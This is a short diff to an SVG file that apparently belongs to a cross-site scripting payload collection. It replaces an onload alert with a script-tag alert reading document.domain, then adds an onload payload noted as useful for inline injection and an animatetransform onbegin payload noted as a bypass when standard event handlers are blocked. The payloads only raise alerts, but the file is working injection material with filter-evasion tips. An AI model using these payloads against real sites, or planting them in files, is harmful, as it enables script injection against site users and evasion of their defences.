@@ -1,3 +1,9 @@
-<svg xmlns="http://www.w3.org/2000/svg">
-  <circle cx="50" cy="50" r="40" onload="alert('Event Handler XSS')"/>
+<svg xmlns="http://w3.org" viewBox="0 0 100 100">
+  <script>alert(document.domain)</script>
 </svg>
+
+<!-- Event handler payload (useful for inline injection) -->
+<svg onload="alert(1)">
+
+<!-- Animation event bypass (often used when standard events are blocked) -->
+<svg><animatetransform onbegin="alert(1)">
